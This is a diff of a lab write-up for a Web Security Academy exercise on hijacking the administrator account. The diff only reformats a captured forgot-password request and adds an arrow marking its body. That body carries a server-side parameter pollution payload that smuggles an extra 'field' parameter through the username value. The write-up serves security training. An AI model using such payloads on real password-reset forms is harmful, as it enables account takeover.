@@ -90,18 +90,20 @@ To solve the lab, log in as the `administrator` and delete `carlos`.
         accept: */*
         accept-language: en-US,en;q=0.5
         accept-encoding: gzip, deflate, br, zstd
-        referer: https://uuid.web-security-academy.net/forgot-password
-        content-type: x-www-form-urlencoded
-        content-length: 73
-        origin: https://uuid.web-security-academy.net
-        cookie: session=bx0O0PYLOGi1GC6qvityfzVv7Ex3VCdC
-        sec-fetch-dest: empty
-        sec-fetch-mode: cors
-        sec-fetch-site: same-origin
-        priority: u=0
-        te: trailers
-
+        referer: https://uuid.web-security-academy.net/forgot-password          
+        content-type: x-www-form-urlencoded                                     
+        content-length: 73                                                      
+        origin: https://uuid.web-security-academy.net                           
+        cookie: session=bx0O0PYLOGi1GC6qvityfzVv7Ex3VCdC                        
+        sec-fetch-dest: empty                                                   
+        sec-fetch-mode: cors                                                    
+        sec-fetch-site: same-origin                                             
+        priority: u=0                                                           
+        te: trailers                                                            
+                                                                                
         csrf=YCtubTgoFPyal8fAO0kXNuKC90RZvtTi&username=administrator%26field=FUZZ%23
+                                                                               ^
+                                                                               |
         ```
 
 > NOTE:<br>
